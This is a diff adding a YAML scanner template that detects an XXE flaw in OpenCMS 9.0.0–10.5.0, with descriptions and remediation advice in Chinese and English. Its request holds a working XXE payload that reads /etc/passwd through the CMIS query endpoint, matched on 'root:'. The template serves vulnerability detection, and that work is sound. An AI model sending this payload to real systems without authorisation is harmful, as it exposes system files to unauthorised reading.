@@ -1,0 +1,69 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1476
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /opencms/cmisatom/cmis-online/query
+    Headers: 'Content-Type: application/cmisquery+xml'
+    PostData: <?xml version='1.0' encoding='UTF-8'?><!DOCTYPE root [<!ENTITY test SYSTEM 'file:///etc/passwd'>]><cmis:query xmlns:cmis="<http://docs.oasis-open.org/ns/cmis/core/200908/>"><cmis:statement>&test;</cmis:statement><cmis:searchAllVersions>false</cmis:searchAllVersions><cmis:includeAllowableActions>false</cmis:includeAllowableActions><cmis:includeRelationships>none</cmis:includeRelationships><cmis:renditionFilter>cmis:none</cmis:renditionFilter><cmis:maxItems>100</cmis:maxItems><cmis:skipCount>0</cmis:skipCount></cmis:query>
+    AdditionalParams: ""
+    Remark: 探测请求：XXE 实体读取 /etc/passwd
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 'root:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: OpenCMS XXE漏洞
+    Description: |-
+      OpenCMS 9.0.0 - 10.5.0 OpenCms 是一个专业级别的开源网站内容管理系统。由于服务端接收和解析了来自用户端的 XML 数据，且未对引用的外部实体进行适当处理，导致容易受到XML外部实体注入（XXE）攻击。
+      XXE 实体指向 file:///etc/passwd，响应命中 root: 即判定；只读探测。
+      XXE 不回显（需 OOB）或禁用外部实体时漏报。
+    Solution: 禁用 XML 外部实体（DTD/ENTITY）；升级解析库；对 XML 输入做过滤。
+    AffectedProducts: 暂无
+  en:
+    Name: OpenCMS XXE
+    Description: |-
+      XXE entity points at file:///etc/passwd; "root:" in the response confirms it. Read-only.
+      Misses for non-echoing XXE or disabled external entities.
+    Solution: Disable XML external entities (DTD/ENTITY); upgrade the parser library; filter XML input.
+    AffectedProducts: OpenCMS
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
